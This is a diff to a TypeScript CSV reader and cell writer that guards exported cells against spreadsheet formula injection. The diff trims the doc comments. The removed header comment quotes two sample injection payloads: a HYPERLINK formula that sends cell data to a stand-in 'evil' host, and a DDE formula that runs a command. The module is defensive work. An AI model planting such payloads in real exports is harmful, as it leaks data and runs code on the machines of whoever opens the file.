@@ -1,20 +1,9 @@
 /**
- * CSV for the suite: one reader and one cell writer, with one rule about formulas. Six products had their own
- * parser or escaper, and three different answers to "what does a spreadsheet run": Pampas prefixed every leading
- * `+` and `-` (so every exported phone number carried a stray apostrophe), Fennec and Cape exempted a phone number,
- * and Cape's report export guarded only text. The rule below is the one they all follow now.
- *
- * **Formula injection (CSV injection).** Excel, Sheets and LibreOffice run a cell that opens with `=`, `+`, `-` or
- * `@` as a formula, and a tab or CR in front of one does not stop them. Exported values come from forms, emails,
- * scrapes and uploads, so `=HYPERLINK("https://evil/?"&A1)` or `+cmd|' /C calc'!A0` typed by an outsider runs on
- * the machine of whoever opens the export. {@link csvCell} writes a leading `'` in front of such a cell, which every
- * spreadsheet shows as text.
- *
- * **The one exemption: a number.** A cell that is `+` or `-` followed only by digits, spaces, `(`, `)`, `.` and `-`
- * (`+971 50 123 4567`, `-12.5`, `+1 (212) 555-0132`) is left alone. It holds no letter, so no function name, no cell
- * reference and no DDE target (`|`, `!`) can be in it; the worst a spreadsheet can do is arithmetic on it. Guarding
- * it would put an apostrophe through every phone column and break a round trip, for a threat that is not there.
- * `=` and `@` are never exempt: `=1+1` is a formula a person typed, and is shown as typed.
+ * One CSV reader and one cell writer. A cell that opens with `=`, `+`, `-` or `@` runs as a formula in a
+ * spreadsheet, even behind a tab or CR, and exported values come from outsiders. {@link csvCell} puts a `'` in
+ * front, which every spreadsheet shows as text.
+ * The one exemption is `+` or `-` followed only by digits and phone punctuation: it can name no function or cell,
+ * and guarding it would put an apostrophe through every phone column. `=` and `@` are never exempt.
  */
 
 /** Characters that start a formula when they lead a cell. */
@@ -27,34 +16,27 @@ export function isCsvFormula(text: string): boolean {
   return FORMULA_LEADER.test(text) && !PLAIN_NUMBER.test(text);
 }
 
-/** `text` as a spreadsheet will show it, never run it: a leading `'` in front of a formula, else unchanged. */
+/** A leading `'` in front of a formula, else unchanged. */
 export function guardCsvFormula(text: string): string {
   return isCsvFormula(text) ? `'${text}` : text;
 }
 
 /**
- * Undo {@link guardCsvFormula} on a cell read back in, so an export re-imported is not one apostrophe longer each
- * time. It strips only an apostrophe in front of a formula leader, the shape the guard writes; a value that really
- * begins with an apostrophe (`'tis`) is kept.
+ * Undo {@link guardCsvFormula}, so an export re-imported is not one apostrophe longer each time. Only an
+ * apostrophe in front of a formula leader goes; `'tis` is kept.
  */
 export function unguardCsvFormula(text: string): string {
   return /^'[=+\-@\t\r]/.test(text) ? text.slice(1) : text;
 }
 
 export interface CsvCellOptions {
-  /**
-   * `needed` (the default): quote only a cell holding a quote, the delimiter, CR or LF (RFC 4180). `always`: quote
-   * every cell.
-   */
+  /** `needed` (the default) quotes only a cell holding a quote, the delimiter, CR or LF. */
   quote?: "needed" | "always";
   /** The separator the cell is written for; default `,`. */
   delimiter?: string;
 }
 
-/**
- * One cell, ready to join: null and undefined are empty, an object is its JSON, anything else its string; then the
- * formula guard; then RFC 4180 quoting, with embedded quotes doubled.
- */
+/** null and undefined are empty, an object is its JSON; then the formula guard, then RFC 4180 quoting. */
 export function csvCell(value: unknown, opts: CsvCellOptions = {}): string {
   const raw = value === null || value === undefined ? "" : typeof value === "object" ? JSON.stringify(value) : String(value);
   const text = guardCsvFormula(raw);
@@ -70,8 +52,8 @@ export function csvLine(values: readonly unknown[], opts: CsvCellOptions = {}): 
 
 export interface ParseCsvOptions {
   /**
-   * `,` (the default), `;`, a tab, or `auto`: whichever of the two the first line holds more of, for a spreadsheet saved
-   * in a locale whose list separator is `;`.
+   * `auto`: whichever of `,` and `;` the first line holds more of, for a locale whose list separator is `;`. Default
+   * `,`.
    */
   delimiter?: "," | ";" | "\t" | "auto";
   /** Keep a line with nothing in it as a row (a preview drawing the file as it is). Default: dropped. */
@@ -79,11 +61,9 @@ export interface ParseCsvOptions {
 }
 
 /**
- * RFC 4180 rows: quoted fields may hold the delimiter, doubled quotes and line breaks; CRLF, LF or CR end a row; a
- * leading byte-order mark is dropped. A quote opens a quoted field only at the very start of one: elsewhere it is a
- * literal character, as in every spreadsheet, so one stray inch mark (`Needs 6" clearance`) cannot swallow every
- * row after it. Cells are returned as written: no trimming, and no formula guard undone (that is
- * {@link unguardCsvFormula}, for an importer that reads its own exports).
+ * RFC 4180 rows. A quote opens a quoted field only at the very start of one, so a stray inch mark (`Needs 6"
+ * clearance`) cannot swallow every row after it. Cells are returned as written: no trimming, and no formula guard
+ * undone ({@link unguardCsvFormula}).
  */
 export function parseCsv(text: string, opts: ParseCsvOptions = {}): string[][] {
   const src = text.charCodeAt(0) === 0xfeff ? text.slice(1) : text;
